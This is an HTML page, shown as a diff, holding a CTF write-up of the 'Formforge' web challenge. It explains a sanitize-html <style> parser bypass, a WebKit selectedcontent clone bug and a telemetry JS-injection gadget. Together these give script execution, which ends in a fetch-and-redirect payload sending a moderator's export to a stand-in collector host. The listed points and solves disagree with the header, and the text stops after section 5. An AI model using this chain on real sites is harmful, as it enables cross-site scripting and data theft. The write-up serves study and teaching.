@@ -1,0 +1,274 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Formforge · BackdoorCTF 2026 write-up · zham</title>
+<meta name="description" content="A style-tag parser split, a WebKit clone bug and strict-CSP exfiltration. Web, 400 pts, 227 solves at BackdoorCTF 2026.">
+<link rel="canonical" href="https://backdoorctf-2026-writeups.pages.dev/writeups/formforge/">
+<meta name="theme-color" content="#0f0f11">
+<meta name="color-scheme" content="dark">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="BackdoorCTF 2026 write-ups">
+<meta property="og:title" content="Formforge · BackdoorCTF 2026 write-up · zham">
+<meta property="og:description" content="A style-tag parser split, a WebKit clone bug and strict-CSP exfiltration. Web, 400 pts, 227 solves at BackdoorCTF 2026.">
+<meta property="og:url" content="https://backdoorctf-2026-writeups.pages.dev/writeups/formforge/">
+<meta property="og:image" content="https://backdoorctf-2026-writeups.pages.dev/assets/og/formforge.jpg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Formforge · BackdoorCTF 2026 write-up · zham">
+<meta name="twitter:description" content="A style-tag parser split, a WebKit clone bug and strict-CSP exfiltration. Web, 400 pts, 227 solves at BackdoorCTF 2026.">
+<meta name="twitter:image" content="https://backdoorctf-2026-writeups.pages.dev/assets/og/formforge.jpg">
+<link rel="icon" href="/assets/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/assets/site.css">
+<link rel="stylesheet" href="/assets/code.css">
+<script src="/assets/site.js" defer></script>
+</head>
+<body class="page-writeup c-web">
+<a class="skip" href="#main">Skip to content</a>
+<header class="topbar">
+  <div class="wrap">
+    <div class="topbar-inner">
+      <a class="brand" href="/" aria-label="BackdoorCTF 2026 write-ups, home">
+        <svg viewBox="0 0 32 32" aria-hidden="true"><rect x="1" y="1" width="30" height="30" rx="9" fill="#1a191e" stroke="rgba(255,255,255,.16)"/><path d="M10 24V13.5a6 6 0 0 1 12 0V24" fill="none" stroke="#ff8577" stroke-width="2.6" stroke-linecap="round"/><circle cx="16" cy="17" r="2.1" fill="#f5f1e8"/><rect x="15" y="18.2" width="2" height="4" rx="1" fill="#f5f1e8"/></svg>
+        <span class="brand-text"><b>BackdoorCTF 2026</b><small>write-ups by zham</small></span>
+      </a>
+      <nav class="pillnav" id="pillnav" aria-label="Main"><a href="/#board">Board</a><a href="/#receipt">Receipt</a><a href="/#about">About</a></nav>
+      <div class="topbar-actions">
+        <a class="ghost-btn" href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M12 .5C5.65.5.5 5.65.5 12a11.5 11.5 0 0 0 7.86 10.92c.58.1.79-.25.79-.56v-2c-3.2.7-3.88-1.37-3.88-1.37-.53-1.34-1.29-1.7-1.29-1.7-1.05-.72.08-.7.08-.7 1.16.08 1.77 1.2 1.77 1.2 1.03 1.77 2.7 1.26 3.36.96.1-.75.4-1.26.73-1.55-2.55-.29-5.24-1.28-5.24-5.7 0-1.26.45-2.29 1.19-3.1-.12-.29-.52-1.46.11-3.05 0 0 .97-.31 3.18 1.18a11 11 0 0 1 5.79 0c2.2-1.49 3.17-1.18 3.17-1.18.63 1.59.23 2.76.12 3.05.74.81 1.18 1.84 1.18 3.1 0 4.43-2.69 5.4-5.25 5.69.41.36.78 1.06.78 2.14v3.17c0 .31.2.67.8.56A11.5 11.5 0 0 0 23.5 12C23.5 5.65 18.35.5 12 .5Z"/></svg><span>GitHub</span></a>
+        <button class="menu-btn" type="button" aria-label="Open menu" aria-expanded="false" aria-controls="pillnav"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg></button>
+      </div>
+    </div>
+  </div>
+</header>
+<main id="main">
+<div class="wu-top">
+  <div class="wrap">
+    <header class="wu-hero c-web">
+      <a class="crumb" href="/#board"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M19 12H5M11 18l-6-6 6-6"/></svg> All write-ups</a>
+      <div class="wu-tags">
+        <span class="tag tag-web">Web</span>
+        <span class="wu-pts">400 pts</span>
+        <span class="wu-solves">227 solves</span>
+        <span class="wu-date">Dec 20, 2026 · 1:23 PM</span>
+      </div>
+      <h1>Formforge</h1>
+      <p class="wu-hook">A style-tag parser split, a WebKit clone bug and strict-CSP exfiltration.</p>
+      <details class="flag-spoiler">
+  <summary>
+    <span class="fs-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="8" cy="15" r="4"/><path d="m11 12 8-8M15 8l3 3M18 5l2 2"/></svg></span>
+    <span class="fs-text"><span class="fs-closed">Reveal flag</span><span class="fs-open">Flag revealed</span></span>
+    <span class="fs-hint">spoiler</span>
+  </summary>
+  <div class="flag-body">
+    <code>flag{f0rmf0rge_s3l3ct3dc0nt3nt_mXSS}</code>
+    <button class="copy-btn" type="button" data-copy="flag{f0rmf0rge_s3l3ct3dc0nt3nt_mXSS}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg><span class="copy-label">Copy</span></button>
+  </div>
+</details>
+    </header>
+  </div>
+</div>
+
+<div class="wrap">
+  <div class="wu-layout">
+    <aside class="toc" aria-label="On this page"><p class="toc-title">On this page</p><ol><li class="toc-h2"><a href="#1-what-we-got">1. What we got</a></li><li class="toc-h2"><a href="#2-the-app-and-its-defenses">2. The app and its defenses</a></li><li class="toc-h2"><a href="#3-the-sanitizer-bypass-style">3. The sanitizer bypass: &lt;/style/&gt;</a></li><li class="toc-h2"><a href="#4-getting-script-execution-in-webkit">4. Getting script execution in WebKit</a></li><li class="toc-h2"><a href="#5-from-script-execution-to-the-flag">5. From script execution to the flag</a></li><li class="toc-h2"><a href="#6-solve-run">6. Solve run</a></li><li class="toc-h2"><a href="#7-flag">7. Flag</a></li><li class="toc-h2"><a href="#8-notes-what-i-learned">8. Notes / what I learned</a></li></ol></aside>
+    <div>
+      <details class="toc-mobile"><summary>On this page<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"/></svg></summary><ol><li class="toc-h2"><a href="#1-what-we-got">1. What we got</a></li><li class="toc-h2"><a href="#2-the-app-and-its-defenses">2. The app and its defenses</a></li><li class="toc-h2"><a href="#3-the-sanitizer-bypass-style">3. The sanitizer bypass: &lt;/style/&gt;</a></li><li class="toc-h2"><a href="#4-getting-script-execution-in-webkit">4. Getting script execution in WebKit</a></li><li class="toc-h2"><a href="#5-from-script-execution-to-the-flag">5. From script execution to the flag</a></li><li class="toc-h2"><a href="#6-solve-run">6. Solve run</a></li><li class="toc-h2"><a href="#7-flag">7. Flag</a></li><li class="toc-h2"><a href="#8-notes-what-i-learned">8. Notes / what I learned</a></li></ol></details>
+      <article class="prose">
+<h2 id="1-what-we-got">1. What we got</h2>
+<blockquote>
+<p>Design a form, preview it, submit for moderation. The moderator reviews
+submissions in a browser. Your goal: run code in the moderator's session
+(strict CSP) and read <code>/moderator/export</code>.</p>
+</blockquote>
+<p>Web, 410 points, 215 solves, author <code>burn</code>. Target: <code>http://136.71.2.216:6011/</code>.</p>
+<p><code>public.zip</code> contains the Express app and the moderator bot. The relevant files are <code>app/server.js</code>, <code>app/lib/sanitize.js</code>, <code>app/static/js/preview.js</code>, <code>bot/bot.js</code> and <code>package.json</code>. The app pins <code>sanitize-html</code> 2.17.5 and Playwright 1.65.1.</p>
+<figure class="shot"><img alt="recon" decoding="async" height="1338" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/formforge/01-recon.webp" srcset="/assets/formforge/01-recon-720.webp 720w, /assets/formforge/01-recon.webp 1120w" width="1120"/></figure>
+
+<h2 id="2-the-app-and-its-defenses">2. The app and its defenses</h2>
+<p><code>POST /api/forms</code> sanitizes <code>markup</code> and stores it under a random 12-hex id. <code>GET /forms/:id</code> then returns a preview page:</p>
+<ul>
+<li>the sanitized markup is embedded as JSON inside <code>&lt;script type="application/json" id="form-data"&gt;</code>, with every <code>&lt;</code> escaped as <code>\u003c</code>;</li>
+<li>the page loads <code>preview.js</code>, <code>widget.js?label=Preview</code> and <code>telemetry.js?page=/forms/&lt;id&gt;</code>;</li>
+<li>the response carries a strict CSP:</li>
+</ul>
+<div class="code-block"><div class="code-head"><span class="code-lang">text</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-text">default-src 'none'; script-src 'self'; connect-src 'self'; img-src 'self';
+style-src 'self'; base-uri 'none'; frame-src 'none'; child-src 'none'
+</code></pre></div>
+<p><code>GET /moderator/export</code> returns the flag only when the request has the <code>ff_mod</code> cookie equal to <code>MOD_TOKEN</code>. The bot polls <code>/api/queue</code> every 3 seconds, adds that cookie for the target origin, opens the reported form in Playwright WebKit, waits 1.5 seconds and closes the browser. The container is <code>mcr.microsoft.com/playwright:v1.65.1-jammy</code>, and the callback user-agent is Safari 27.2.</p>
+<p>The sanitizer allowlist is:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">javascript</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-js"><span class="kd">const</span><span class="w"> </span><span class="nx">OPTS</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span>
+<span class="w">  </span><span class="nx">allowedTags</span><span class="o">:</span><span class="w"> </span><span class="p">[</span><span class="s1">'b'</span><span class="p">,</span><span class="s1">'i'</span><span class="p">,</span><span class="s1">'em'</span><span class="p">,</span><span class="s1">'strong'</span><span class="p">,</span><span class="s1">'a'</span><span class="p">,</span><span class="s1">'p'</span><span class="p">,</span><span class="s1">'br'</span><span class="p">,</span><span class="s1">'h1'</span><span class="p">,</span><span class="s1">'h2'</span><span class="p">,</span><span class="s1">'h3'</span><span class="p">,</span><span class="s1">'label'</span><span class="p">,</span><span class="s1">'input'</span><span class="p">,</span><span class="s1">'form'</span><span class="p">,</span><span class="s1">'ul'</span><span class="p">,</span><span class="s1">'ol'</span><span class="p">,</span><span class="s1">'li'</span><span class="p">,</span><span class="s1">'style'</span><span class="p">],</span>
+<span class="w">  </span><span class="nx">allowedAttributes</span><span class="o">:</span><span class="w"> </span><span class="p">{},</span>
+<span class="w">  </span><span class="nx">allowVulnerableTags</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="p">};</span>
+</code></pre></div>
+<p><code>style</code> is allowed and <code>allowVulnerableTags</code> is true. <code>preview.js</code> is the obstacle:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">javascript</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-js"><span class="kd">var</span><span class="w"> </span><span class="nx">tpl</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">document</span><span class="p">.</span><span class="nx">createElement</span><span class="p">(</span><span class="s1">'template'</span><span class="p">);</span>
+<span class="nx">tpl</span><span class="p">.</span><span class="nx">innerHTML</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">JSON</span><span class="p">.</span><span class="nx">parse</span><span class="p">(</span><span class="nx">raw</span><span class="p">.</span><span class="nx">textContent</span><span class="p">);</span>
+<span class="kd">var</span><span class="w"> </span><span class="nx">strip</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">tpl</span><span class="p">.</span><span class="nx">content</span><span class="p">.</span><span class="nx">querySelectorAll</span><span class="p">(</span><span class="s1">'svg &gt; script'</span><span class="p">);</span>
+<span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kd">var</span><span class="w"> </span><span class="nx">k</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mf">0</span><span class="p">;</span><span class="w"> </span><span class="nx">k</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="nx">strip</span><span class="p">.</span><span class="nx">length</span><span class="p">;</span><span class="w"> </span><span class="nx">k</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="nx">strip</span><span class="p">[</span><span class="nx">k</span><span class="p">].</span><span class="nx">remove</span><span class="p">();</span>
+<span class="nx">el</span><span class="p">.</span><span class="nx">innerHTML</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">tpl</span><span class="p">.</span><span class="nx">innerHTML</span><span class="p">;</span>
+<span class="nx">sweep</span><span class="p">(</span><span class="nx">el</span><span class="p">);</span>
+<span class="k">try</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="ow">new</span><span class="w"> </span><span class="nx">MutationObserver</span><span class="p">(</span><span class="kd">function</span><span class="p">(){</span><span class="w"> </span><span class="nx">sweep</span><span class="p">(</span><span class="nx">el</span><span class="p">);</span><span class="w"> </span><span class="p">}).</span><span class="nx">observe</span><span class="p">(</span><span class="nx">el</span><span class="p">,</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nx">childList</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span><span class="w"> </span><span class="nx">subtree</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="w"> </span><span class="p">});</span><span class="w"> </span><span class="p">}</span><span class="w"> </span><span class="k">catch</span><span class="w"> </span><span class="p">(</span><span class="nx">_</span><span class="p">)</span><span class="w"> </span><span class="p">{}</span>
+</code></pre></div>
+<p><code>sweep</code> removes <code>iframe,frame,object,embed,frameset,portal</code> synchronously and recurses into shadow roots. The MutationObserver re-runs it on later child-list changes. So inline event handlers are blocked by CSP, fragment-inserted scripts are inert, direct <code>svg &gt; script</code> children are stripped, and iframe or object payloads are removed before they load.</p>
+<p>There is one useful same-origin script endpoint in <code>server.js</code>:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">javascript</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-js"><span class="nx">app</span><span class="p">.</span><span class="nx">get</span><span class="p">(</span><span class="s1">'/static/js/telemetry.js'</span><span class="p">,</span><span class="w"> </span><span class="p">(</span><span class="nx">req</span><span class="p">,</span><span class="w"> </span><span class="nx">res</span><span class="p">)</span><span class="w"> </span><span class="p">=&gt;</span><span class="w"> </span><span class="p">{</span>
+<span class="w">  </span><span class="kd">const</span><span class="w"> </span><span class="nx">page</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">String</span><span class="p">(</span><span class="nx">req</span><span class="p">.</span><span class="nx">query</span><span class="p">.</span><span class="nx">page</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="s1">''</span><span class="p">).</span><span class="nx">replace</span><span class="p">(</span><span class="sr">/"/g</span><span class="p">,</span><span class="w"> </span><span class="s1">'\\"'</span><span class="p">);</span>
+<span class="w">  </span><span class="p">...</span>
+<span class="w">  </span><span class="kd">var</span><span class="w"> </span><span class="nx">__page</span><span class="o">=</span><span class="s2">"${page}"</span><span class="p">;</span>
+</code></pre></div>
+<p>Only <code>"</code> is escaped. If the raw query starts with <code>\";</code>, the server emits <code>\\";</code> and the quote closes the JS string. That gives us arbitrary same-origin JavaScript, but it has to be loaded under <code>script-src 'self'</code>. <code>widget.js</code> uses <code>JSON.stringify</code>, so it is safe and not useful.</p>
+<figure class="shot"><img alt="preview, CSP and bot" decoding="async" height="1128" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/formforge/02-preview.webp" srcset="/assets/formforge/02-preview-720.webp 720w, /assets/formforge/02-preview.webp 1120w" width="1120"/></figure>
+
+<h2 id="3-the-sanitizer-bypass-style">3. The sanitizer bypass: <code>&lt;/style/&gt;</code></h2>
+<p>In sanitize-html 2.17.5, the <code>ontext</code> handler does <code>result += text</code> for an allowed <code>&lt;style&gt;</code> element. htmlparser2 treats <code>&lt;style&gt;</code> as raw text; its tokenizer only accepts <code>&lt;/style</code> when the next byte is <code>&gt;</code> or whitespace, so <code>&lt;/style/&gt;</code> does not close the raw-text state. The HTML5 parser also accepts a solidus on an end tag: <code>&lt;/style/&gt;</code> closes the <code>&lt;style&gt;</code> element.</p>
+<p>Put the markup after <code>&lt;/style/&gt;</code>, then close the original style tag at the end:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">html</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-html"><span class="p">&lt;</span><span class="nt">style</span><span class="p">&gt;</span><span class="nt">x</span><span class="o">&lt;/</span><span class="nt">style</span><span class="o">/&gt;</span>
+<span class="w">  </span><span class="o">..</span><span class="p">.</span><span class="nc">arbitrary</span><span class="w"> </span><span class="nt">markup</span><span class="w"> </span><span class="nt">and</span><span class="w"> </span><span class="nt">attributes</span><span class="o">...</span>
+<span class="p">&lt;/</span><span class="nt">style</span><span class="p">&gt;</span>
+</code></pre></div>
+<p>sanitize-html sees one <code>&lt;style&gt;</code> element whose text contains everything else, so it returns the input unchanged. The browser closes <code>&lt;style&gt;</code> at <code>&lt;/style/&gt;</code> and parses the rest as live DOM. The allowlist and <code>allowedAttributes: {}</code> do not apply to that text because htmlparser2 never parses it as tags.</p>
+<p>This is the raw-text and solidus parser split that sanitize-html 2.17.6 fixed for disallowed <code>textarea</code>/<code>xmp</code> content (GHSA-jxwj-j7wr-gfrw, the <code>&lt;/textarea/&gt;</code> mis-close). In this challenge <code>style</code> is explicitly allowed, so its text is passed through unescaped.</p>
+<figure class="shot"><img alt="mXSS parser split" decoding="async" height="689" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/formforge/03-mxss.webp" srcset="/assets/formforge/03-mxss-720.webp 720w, /assets/formforge/03-mxss.webp 1600w" width="1600"/></figure>
+
+<h2 id="4-getting-script-execution-in-webkit">4. Getting script execution in WebKit</h2>
+<p>With arbitrary markup, an <code>iframe srcdoc</code> would be the obvious path, and <code>frame-src 'none'</code> does not block <code>srcdoc</code>. But <code>sweep(el)</code> removes the iframe in the same task as <code>el.innerHTML</code>, before the iframe can load. Inline handlers and inline SVG scripts are blocked by CSP. We need a same-origin external script that survives both the strip and the sweep.</p>
+<p>The direct script paths are dead:</p>
+<ul>
+<li>an HTML <code>&lt;script src=...&gt;</code> created by the fragment parser is already started and inert;</li>
+<li>an SVG <code>&lt;script href=...&gt;</code> created by the parser has <code>parserInserted = true</code>; <code>ScriptElement::ignoresLoadRequest()</code> and the parser path keep it inert, and changing the attribute does not revive it;</li>
+<li>inline SVG scripts and SMIL handlers are blocked by CSP;</li>
+<li>direct <code>svg &gt; script</code> children are removed by <code>strip</code> anyway.</li>
+</ul>
+<p>WebKit's <code>&lt;selectedcontent&gt;</code> element supplies the missing clone. When <code>&lt;select&gt;&lt;button&gt;&lt;selectedcontent&gt;</code> connects during the second parse, <code>HTMLSelectedContentElement::postConnectionSteps()</code> reaches <code>HTMLSelectElement::updateSelectedContent()</code>, then <code>HTMLOptionElement::cloneIntoSelectedContent()</code>. In WebKit r2388, the build pinned by Playwright 1.65.1, that function does no filtering at all:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">c++</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-cpp"><span class="kt">void</span><span class="w"> </span><span class="nf">HTMLOptionElement::cloneIntoSelectedContent</span><span class="p">(</span><span class="n">HTMLSelectedContentElement</span><span class="o">&amp;</span><span class="w"> </span><span class="n">selectedContent</span><span class="p">)</span>
+<span class="p">{</span>
+<span class="w">    </span><span class="p">...</span>
+<span class="w">    </span><span class="n">NodeVector</span><span class="w"> </span><span class="n">newChildren</span><span class="p">;</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="n">RefPtr</span><span class="w"> </span><span class="n">child</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">firstChild</span><span class="p">();</span><span class="w"> </span><span class="n">child</span><span class="p">;</span><span class="w"> </span><span class="n">child</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">child</span><span class="o">-&gt;</span><span class="n">nextSibling</span><span class="p">())</span>
+<span class="w">        </span><span class="n">newChildren</span><span class="p">.</span><span class="n">append</span><span class="p">(</span><span class="n">child</span><span class="o">-&gt;</span><span class="n">cloneNode</span><span class="p">(</span><span class="n">CloneSubtree</span><span class="o">::</span><span class="n">Yes</span><span class="p">));</span>
+<span class="w">    </span><span class="n">selectedContent</span><span class="p">.</span><span class="n">replaceChildrenWithoutValidityCheck</span><span class="p">(</span><span class="n">WTF</span><span class="o">::</span><span class="n">move</span><span class="p">(</span><span class="n">newChildren</span><span class="p">));</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>Every direct child of the <code>&lt;option&gt;</code> is deep-cloned, scripts and frames included. WebKit added a filter for script and frame elements on November 7, 2026, after r2388 shipped.</p>
+<p>A cloned SVG script gets a fresh non-parser-inserted element:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">c++</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-cpp"><span class="n">Ref</span><span class="o">&lt;</span><span class="n">Element</span><span class="o">&gt;</span><span class="w"> </span><span class="n">SVGScriptElement</span><span class="o">::</span><span class="n">cloneElementWithoutAttributesAndChildren</span><span class="p">(</span><span class="n">Document</span><span class="o">&amp;</span><span class="w"> </span><span class="n">document</span><span class="p">,</span><span class="w"> </span><span class="n">CustomElementRegistry</span><span class="o">*</span><span class="p">)</span><span class="w"> </span><span class="k">const</span>
+<span class="p">{</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">SVGScriptElement</span><span class="o">::</span><span class="n">create</span><span class="p">(</span><span class="n">tagQName</span><span class="p">(),</span><span class="w"> </span><span class="n">document</span><span class="p">,</span><span class="w"> </span><span class="nb">false</span><span class="p">,</span><span class="w"> </span><span class="n">alreadyStarted</span><span class="p">());</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>The <code>false</code> sets <code>parserInserted = false</code>; the parser-created SVG script in the option still has <code>alreadyStarted() == false</code>. When the clone connects under <code>&lt;selectedcontent&gt;</code>, <code>ScriptElement::postConnectionSteps()</code> sees <code>m_parserInserted == ParserInserted::No</code> and calls <code>prepareScript()</code>, which loads the <code>href</code>. <code>script-src 'self'</code> allows that same-origin load. The original script in <code>&lt;option&gt;</code> stays inert because it is parser-inserted.</p>
+<p>A direct <code>svg &gt; script</code> would have worked too, but <code>preview.js</code>'s <code>strip</code> pass removes direct <code>svg &gt; script</code> children before the second parse. Nesting the script under <code>g</code> keeps it out of <code>querySelectorAll('svg &gt; script')</code>. Because <code>&lt;selectedcontent&gt;</code> builds the clone through the DOM clone path instead of re-parsing the option's markup, the cloned <code>svg &gt; g &gt; script</code> element is connected as a new element and executes.</p>
+<figure class="shot"><img alt="selectedcontent clone path" decoding="async" height="747" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/formforge/05-clone-path.webp" srcset="/assets/formforge/05-clone-path-720.webp 720w, /assets/formforge/05-clone-path.webp 1600w" width="1600"/></figure>
+<p>The local DOM test in WebKit shows both the original option script and the clone, and confirms the script ran (<code>scHTML</code> and <code>selHTML</code> both contain the cloned <code>svg &gt; g &gt; script</code>, and <code>scriptExecuted</code> is 1):</p>
+<figure class="shot"><img alt="DOM proof" decoding="async" height="372" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/formforge/04-dom.webp" srcset="/assets/formforge/04-dom-720.webp 720w, /assets/formforge/04-dom.webp 1120w" width="1120"/></figure>
+
+<h2 id="5-from-script-execution-to-the-flag">5. From script execution to the flag</h2>
+<p>The script has to be same-origin because of <code>script-src 'self'</code>. The <code>telemetry.js?page=</code> endpoint is the gadget:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">javascript</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-js"><span class="kd">const</span><span class="w"> </span><span class="nx">page</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">String</span><span class="p">(</span><span class="nx">req</span><span class="p">.</span><span class="nx">query</span><span class="p">.</span><span class="nx">page</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="s1">''</span><span class="p">).</span><span class="nx">replace</span><span class="p">(</span><span class="sr">/"/g</span><span class="p">,</span><span class="w"> </span><span class="s1">'\\"'</span><span class="p">);</span>
+<span class="p">...</span>
+<span class="kd">var</span><span class="w"> </span><span class="nx">__page</span><span class="o">=</span><span class="s2">"${page}"</span><span class="p">;</span>
+</code></pre></div>
+<p>With <code>page</code> equal to <code>\";&lt;js&gt;//</code>, the query value becomes <code>\\";&lt;js&gt;//</code> after the quote replacement, and the browser parses:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">javascript</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-js"><span class="kd">var</span><span class="w"> </span><span class="nx">__page</span><span class="o">=</span><span class="s2">"\\"</span><span class="p">;</span><span class="o">&lt;</span><span class="nx">js</span><span class="o">&gt;</span><span class="c1">//";</span>
+</code></pre></div>
+<p>The <code>\\</code> is one literal backslash, the next <code>"</code> closes the string, and <code>&lt;js&gt;</code> runs. Our JavaScript is:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">javascript</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-js"><span class="nx">fetch</span><span class="p">(</span><span class="s1">'/moderator/export'</span><span class="p">)</span>
+<span class="w">  </span><span class="p">.</span><span class="nx">then</span><span class="p">(</span><span class="nx">r</span><span class="w"> </span><span class="p">=&gt;</span><span class="w"> </span><span class="nx">r</span><span class="p">.</span><span class="nx">text</span><span class="p">())</span>
+<span class="w">  </span><span class="p">.</span><span class="nx">then</span><span class="p">(</span><span class="nx">f</span><span class="w"> </span><span class="p">=&gt;</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nx">location</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">'https://collector/?f='</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="nb">encodeURIComponent</span><span class="p">(</span><span class="nx">f</span><span class="p">);</span><span class="w"> </span><span class="p">});</span>
+</code></pre></div>
